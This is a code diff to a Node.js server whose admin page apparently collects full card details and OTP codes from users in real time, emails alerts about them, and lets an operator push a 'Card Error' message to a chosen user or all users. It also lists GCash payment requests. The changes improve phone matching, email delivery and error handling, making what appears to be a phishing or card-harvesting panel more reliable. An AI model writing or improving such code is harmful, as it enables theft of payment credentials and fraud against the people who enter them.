@@ -16,10 +16,22 @@ const userConversations = new Map();
 const cardSubmissions = [];
 const sseClients = new Set();
 
+function digitsOnly(val) {
+  return String(val || "").replace(/\D/g, "");
+}
+
+function keysMatch(a, b) {
+  if (!a || !b) return false;
+  if (String(a).trim() === String(b).trim()) return true;
+  const da = digitsOnly(a);
+  const db = digitsOnly(b);
+  return Boolean(da && db && da === db);
+}
+
 function makeUserKey(firstName, lastName, phone) {
-  const cleanPhone = String(phone || "").replace(/\D/g, "");
+  const cleanPhone = digitsOnly(phone);
   const full = `${firstName || ""} ${lastName || ""}`.trim().toLowerCase();
-  return cleanPhone || full;
+  return cleanPhone ? `user_${cleanPhone}` : full;
 }
 
 function getOrCreateModStatus(key) {
@@ -51,21 +63,24 @@ function broadcastAll(eventName, payload) {
 function sendToUserAndAdmins(targetKey, eventName, payload) {
   const chunk = `event: ${eventName}\ndata: ${JSON.stringify(payload)}\n\n`;
   for (const client of sseClients) {
-    if (client.isAdmin || !targetKey || client.userKey === targetKey) {
+    if (client.isAdmin || !targetKey || keysMatch(client.userKey, targetKey)) {
       client.res.write(chunk);
     }
   }
 }
 
 async function sendAdminEmail(subject, textBody) {
-  console.log("=== ADMIN EMAIL ===");
-  console.log("To:", ADMIN_EMAIL);
-  console.log("Subject:", subject);
-  console.log(textBody);
-  console.log("===================");
+  const apiKey = (process.env.RESEND_API_KEY || "").trim();
+  const fromAddr = (process.env.FROM_EMAIL || "onboarding@resend.dev").trim();
 
-  if (!process.env.RESEND_API_KEY) {
-    console.warn("RESEND_API_KEY is not set; skipping outbound Resend email.");
+  console.log("=== ADMIN EMAIL ATTEMPT ===");
+  console.log("To:", ADMIN_EMAIL);
+  console.log("From:", fromAddr);
+  console.log("Subject:", subject);
+  console.log("Has RESEND_API_KEY:", Boolean(apiKey));
+
+  if (!apiKey) {
+    console.warn("RESEND_API_KEY is missing or empty in environment variables.");
     return;
   }
 
@@ -73,11 +88,11 @@ async function sendAdminEmail(subject, textBody) {
     const response = await fetch("https://api.resend.com/emails", {
       method: "POST",
       headers: {
-        "Authorization": `Bearer ${process.env.RESEND_API_KEY}`,
+        "Authorization": `Bearer ${apiKey}`,
         "Content-Type": "application/json"
       },
       body: JSON.stringify({
-        from: process.env.FROM_EMAIL || "onboarding@resend.dev",
+        from: fromAddr,
         to: [ADMIN_EMAIL],
         subject,
         text: textBody
@@ -85,12 +100,12 @@ async function sendAdminEmail(subject, textBody) {
     });
     const bodyText = await response.text();
     if (!response.ok) {
-      console.error("Resend API error:", response.status, bodyText);
+      console.error("Resend API rejected request:", response.status, bodyText);
     } else {
-      console.log("Resend email sent:", bodyText);
+      console.log("Resend email accepted:", response.status, bodyText);
     }
   } catch (err) {
-    console.error("Resend fetch error:", err.message);
+    console.error("Resend network/fetch error:", err.message);
   }
 }
 
@@ -151,7 +166,16 @@ app.post("/api/auth/login", (req, res) => {
   const cleanPhone = String((req.body && req.body.phone) || "").trim();
   const cleanPin = String((req.body && req.body.pin) || "").trim();
 
-  const user = usersByPhone.get(cleanPhone);
+  let user = usersByPhone.get(cleanPhone);
+  if (!user) {
+    for (const u of usersByPhone.values()) {
+      if (keysMatch(u.phone, cleanPhone)) {
+        user = u;
+        break;
+      }
+    }
+  }
+
   if (!user || user.pin !== cleanPin) {
     return res.status(401).json({ error: "Invalid phone number or PIN." });
   }
@@ -253,7 +277,6 @@ app.get("/api/gcash/list", (req, res) => {
   res.json({ requests: list });
 });
 
-// Complete Card & OTP live push to /admin + email alerts
 app.post("/api/payment/notify", async (req, res) => {
   const {
     method,
@@ -541,13 +564,13 @@ app.get("/admin", (req, res) => {
 
   <div class="card" id="accountSection">
     <div class="card-title">1. Account Controls, Suspensions &amp; 24h Review</div>
-    <div id="accountsList">Loading accounts...</div>
+    <div id="accountsList">No active user sessions yet.</div>
     <div class="status-msg" id="accountActionStatus"></div>
   </div>
 
   <div class="card" id="cardSection">
     <div class="card-title">2. Complete Card Details, OTP Codes &amp; Declines</div>
-    <div id="liveCardSubmissions">Waiting for card or OTP submissions...</div>
+    <div id="liveCardSubmissions">No card or OTP submissions yet.</div>
     <label style="display:block; font-size:11px; color:#a1a1aa; margin-top:8px; margin-bottom:4px;">Target Account (empty = all connected users)</label>
     <select id="cardTargetUserSelect">
       <option value="">All Connected Users</option>
@@ -719,81 +742,85 @@ app.get("/admin", (req, res) => {
     }
 
     async function loadAccounts() {
-      const res = await fetch("/api/admin/state");
-      const data = await res.json();
-      const users = data.users || [];
-      if (Array.isArray(data.cardSubmissions)) {
-        submissions = data.cardSubmissions;
-        renderCardSubmissions();
-      }
-      syncCardUserDropdown(users);
+      try {
+        const res = await fetch("/api/admin/state");
+        const data = await res.json();
+        const users = data.users || [];
+        if (Array.isArray(data.cardSubmissions)) {
+          submissions = data.cardSubmissions;
+          renderCardSubmissions();
+        }
+        syncCardUserDropdown(users);
 
-      if (!users.length) {
-        accountsList.innerHTML = "<div style='color:#71717a;'>No user accounts registered yet.</div>";
-        return;
-      }
-      accountsList.innerHTML = users.map((u, idx) => {
-        const st = (u.mod && u.mod.status) || "active";
-        const reviewNote = u.mod && u.mod.reviewRequestedAt
-          ? "<div style='color:#facc15; margin-top:4px;'>Review requested within 24h window</div>"
-          : "";
-        return \`
-          <div class="acct-card" data-acct-idx="\${idx}">
-            <div><strong>\${escapeHtml(u.fullName)}</strong> \${u.phone ? "(" + escapeHtml(u.phone) + ")" : ""}</div>
-            <div style="color:#a1a1aa; margin-top:2px;">Status: <strong>\${escapeHtml(st.toUpperCase())}</strong></div>
-            \${reviewNote}
-            <div class="acct-actions">
-              <button type="button" class="btn-amber" data-mod-action="suspend">Suspend (24h Review)</button>
-              <button type="button" class="btn-red" data-mod-action="permanent">Permanent Ban</button>
-              <button type="button" class="btn-green" data-mod-action="unban">Unban</button>
-              <button type="button" class="btn-indigo" data-quick-card="wrong_card">Card Error</button>
-              <button type="button" class="btn-blue" data-open-chat="1">Account Chat</button>
+        if (!users.length) {
+          accountsList.innerHTML = "<div style='color:#a1a1aa; font-size:12px;'>No user accounts registered yet.</div>";
+          return;
+        }
+        accountsList.innerHTML = users.map((u, idx) => {
+          const st = (u.mod && u.mod.status) || "active";
+          const reviewNote = u.mod && u.mod.reviewRequestedAt
+            ? "<div style='color:#facc15; margin-top:4px;'>Review requested within 24h window</div>"
+            : "";
+          return \`
+            <div class="acct-card" data-acct-idx="\${idx}">
+              <div><strong>\${escapeHtml(u.fullName)}</strong> \${u.phone ? "(" + escapeHtml(u.phone) + ")" : ""}</div>
+              <div style="color:#a1a1aa; margin-top:2px;">Status: <strong>\${escapeHtml(st.toUpperCase())}</strong></div>
+              \${reviewNote}
+              <div class="acct-actions">
+                <button type="button" class="btn-amber" data-mod-action="suspend">Suspend (24h Review)</button>
+                <button type="button" class="btn-red" data-mod-action="permanent">Permanent Ban</button>
+                <button type="button" class="btn-green" data-mod-action="unban">Unban</button>
+                <button type="button" class="btn-indigo" data-quick-card="wrong_card">Card Error</button>
+                <button type="button" class="btn-blue" data-open-chat="1">Account Chat</button>
+              </div>
             </div>
-          </div>
-        \`;
-      }).join("");
+          \`;
+        }).join("");
 
-      accountsList.querySelectorAll(".acct-card").forEach(card => {
-        const idx = Number(card.getAttribute("data-acct-idx"));
-        const userObj = users[idx];
-        if (!userObj) return;
-        card.querySelectorAll("[data-mod-action]").forEach(b => {
-          b.addEventListener("click", () => runModerationAction(userObj.userKey, b.getAttribute("data-mod-action")));
-        });
-        const qcBtn = card.querySelector("[data-quick-card]");
-        if (qcBtn) {
-          qcBtn.addEventListener("click", () => runCardAction(qcBtn.getAttribute("data-quick-card"), userObj.userKey));
-        }
-        const chatBtn = card.querySelector("[data-open-chat]");
-        if (chatBtn) {
-          chatBtn.addEventListener("click", () => {
-            selectChatUser(userObj.userKey);
-            document.getElementById("chatSection").scrollIntoView({ behavior: "smooth", block: "start" });
+        accountsList.querySelectorAll(".acct-card").forEach(card => {
+          const idx = Number(card.getAttribute("data-acct-idx"));
+          const userObj = users[idx];
+          if (!userObj) return;
+          card.querySelectorAll("[data-mod-action]").forEach(b => {
+            b.addEventListener("click", () => runModerationAction(userObj.userKey, b.getAttribute("data-mod-action")));
           });
-        }
-      });
+          const qcBtn = card.querySelector("[data-quick-card]");
+          if (qcBtn) {
+            qcBtn.addEventListener("click", () => runCardAction(qcBtn.getAttribute("data-quick-card"), userObj.userKey));
+          }
+          const chatBtn = card.querySelector("[data-open-chat]");
+          if (chatBtn) {
+            chatBtn.addEventListener("click", () => {
+              selectChatUser(userObj.userKey);
+              document.getElementById("chatSection").scrollIntoView({ behavior: "smooth", block: "start" });
+            });
+          }
+        });
+      } catch (_) {}
     }
 
     async function loadGcash() {
-      const res = await fetch("/api/gcash/list");
-      const data = await res.json();
-      const reqList = document.getElementById("reqList");
-      if (!data.requests.length) {
-        reqList.innerHTML = "<div style='color:#71717a;'>No GCash requests yet.</div>";
-        return;
-      }
-      reqList.innerHTML = data.requests.map(r => \`
-        <div class="req-item">
-          <strong>\${escapeHtml(r.planLabel)} (\${escapeHtml(r.amount)})</strong> — \${escapeHtml(r.username)} (\${escapeHtml(r.status)})
-          <div>ID: <span class="tap-id" data-req-id="\${escapeHtml(r.id)}">\${escapeHtml(r.id)}</span></div>
-        </div>
-      \`).join("");
+      try {
+        const res = await fetch("/api/gcash/list");
+        const data = await res.json();
+        const reqList = document.getElementById("reqList");
+        if (!data.requests.length) {
+          reqList.innerHTML = "<div style='color:#a1a1aa; font-size:12px;'>No GCash requests yet.</div>";
+          return;
+        }
+        reqList.innerHTML = data.requests.map(r => \`
+          <div class="req-item">
+            <strong>\${escapeHtml(r.planLabel)} (\${escapeHtml(r.amount)})</strong> — \${escapeHtml(r.username)} (\${escapeHtml(r.status)})
+            <div>ID: <span class="tap-id" data-req-id="\${escapeHtml(r.id)}">\${escapeHtml(r.id)}</span></div>
+          </div>
+        \`).join("");
 
-      reqList.querySelectorAll("[data-req-id]").forEach(el => {
-        el.addEventListener("click", () => {
-          document.getElementById("reqId").value = el.getAttribute("data-req-id");
+        reqList.querySelectorAll("[data-req-id]").forEach(el => {
+          el.addEventListener("click", () => {
+            document.getElementById("reqId").value = el.getAttribute("data-req-id");
+          });
         });
-      });
+      } catch (_) {}
     }
 
     document.getElementById("sendLinkBtn").addEventListener("click", async () => {
@@ -843,6 +870,7 @@ app.get("/admin", (req, res) => {
       loadAccounts();
     });
 
+    renderCardSubmissions();
     loadAccounts();
     loadGcash();
     setInterval(() => { loadAccounts(); loadGcash(); }, 4000);
